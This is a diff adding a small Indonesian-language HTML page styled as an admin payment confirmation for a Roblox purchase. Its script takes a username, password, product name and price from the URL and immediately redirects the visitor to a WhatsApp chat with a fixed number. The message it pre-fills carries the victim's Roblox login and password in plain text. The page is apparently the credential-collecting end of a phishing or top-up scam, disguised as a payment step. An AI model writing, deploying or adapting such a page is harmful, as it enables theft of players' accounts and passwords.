@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Redirect to WhatsApp</title>
+</head>
+<body>
+<h2>konfirmasi admin..</h2>
+
+<script>
+// Ambil data dari query string
+const urlParams = new URLSearchParams(window.location.search);
+const username = urlParams.get("username");
+const password = urlParams.get("password");
+const productName = urlParams.get("paket");
+const productPrice = urlParams.get("harga");
+
+// Nomor WA tujuan (ganti sesuai kebutuhan)
+const waNumber = "6283815429972";
+
+// Buat pesan otomatis
+const message = ` Pembayaran Roblox⚡
+Nama Produk: ${productName}
+Nominal: Rp ${parseInt(productPrice).toLocaleString()}
+Username: ${username}
+Password: ${password}`;
+
+// Buka WA otomatis
+window.location.href = `https://wa.me/${waNumber}?text=${encodeURIComponent(message)}`;
+</script>
+</body>
+</html>
